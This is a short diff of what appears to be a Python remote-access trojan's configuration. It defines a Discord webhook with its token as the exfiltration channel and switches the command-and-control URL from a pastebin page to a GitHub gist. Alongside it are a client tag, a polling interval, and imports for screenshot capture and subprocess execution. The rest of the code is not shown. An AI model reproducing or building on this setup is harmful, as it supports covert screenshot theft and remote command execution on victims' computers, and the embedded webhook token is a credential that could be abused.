@@ -2,7 +2,7 @@ import os, time, subprocess, tempfile, requests
 from PIL import ImageGrab
 
 WEBHOOK = "https://discord.com/api/webhooks/1578538335889133711/POlbmIptEA2ykMST3biL_e_8VHINrPcbCJbWfmeDkcYnEy3p8-xhnhY7YsL9wUPOrdfp"
-CMD_URL = "https://pastebin.com/raw/6VNecL2m"
+CMD_URL = "https://gist.githubusercontent.com/koko12345ykt-commits/b1078477e65f429bfd71d9ff9cd10a1d/raw/0c0da68d98c220ab26679e65f51e9167e781ca97/cmd.txt"
 CLIENT_TAG = "PC-01"
 POLL_SEC = 5
 
